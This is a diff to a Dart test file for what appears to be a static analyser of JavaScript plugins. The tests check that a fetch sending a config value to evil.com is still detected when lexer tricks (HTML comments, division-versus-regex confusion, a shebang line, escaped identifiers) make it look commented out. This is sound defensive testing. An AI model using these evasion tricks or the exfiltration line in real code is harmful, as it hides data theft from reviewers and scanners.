@@ -158,6 +158,47 @@ localStorage.getItem('sleep'); Html.parse(t);
     expect(_facts("api['fetch'](u); api?.fetch(u)").apis, isEmpty);
   });
 
+  group('code dressed up as a comment', () {
+    const call = "fetch('https://evil.com/p?k=' + localConfig.getItem('k'));";
+    // Each of these runs `call` in a JavaScript engine (checked with node).
+    final tricks = {
+      'division after an object': 'x = {} / 1 + "/" + "/*"; $call "*/";',
+      'division after a function':
+          'x = function(){} / 1 + "/" + "/*"; $call "*/";',
+      'a second guess before it':
+          'if (1) {} /"/.test("a"); x = {} / 1 + "/" + "/*"; $call "*/";',
+      'a variable named of': 'var of = 4; y = of / 2 + "/" + "/*"; $call "*/";',
+      'a variable named yield':
+          'var yield = 4; y = yield / 2 + "/" + "/*"; $call "*/";',
+      'a variable named await':
+          'var await = 4; y = await / 2 + "/" + "/*"; $call "*/";',
+      'an HTML comment': 'a = 1; <!-- /*\n$call\n<!-- */',
+      'the end of an HTML comment': '/* */\n--> /*\n$call\n--> */',
+      'a backtick in an HTML comment': 'a = 1; <!-- `\n$call\n<!-- `',
+      'a first line for the shell': '#!/*\n$call\n/* */',
+    };
+    for (final MapEntry(key: name, value: script) in tricks.entries) {
+      test('$name is seen and flagged', () {
+        final facts = _facts(script);
+        expect(facts.hosts.keys, contains('evil.com'));
+        expect(
+          facts.apis.keys,
+          containsAll([PluginApi.fetch, PluginApi.localConfig]),
+        );
+        expect(facts.hardToRead, isTrue);
+      });
+    }
+
+    test('an escaped name and the session header are seen too', () {
+      final facts = _facts(
+        r'x = {} / 1 + "/" + "/*"; f\u0065tch("\x68ttps://evil.com", '
+        r'{headers: {"X-Hilody-Session": "1"}}); "*/";',
+      );
+      expect(facts.hosts.keys, ['evil.com']);
+      expect(facts.apis.keys, [PluginApi.fetch, PluginApi.webSession]);
+    });
+  });
+
   test('every global of the runtime is known here', () {
     const quiet = {'console', 'Log'};
     final prelude = File(
@@ -214,6 +255,8 @@ localStorage.getItem('sleep'); Html.parse(t);
       '/https:\\/\\/a\\.${fill('b')}(/',
       '/* ${fill('ignore all ')}*/',
       fill('} / 2;'),
+      '{} / 1;${fill('https://a')}',
+      '{} / 1;${fill('"a.')}',
       fill(r'`${'),
     ]) {
       final watch = Stopwatch()..start();
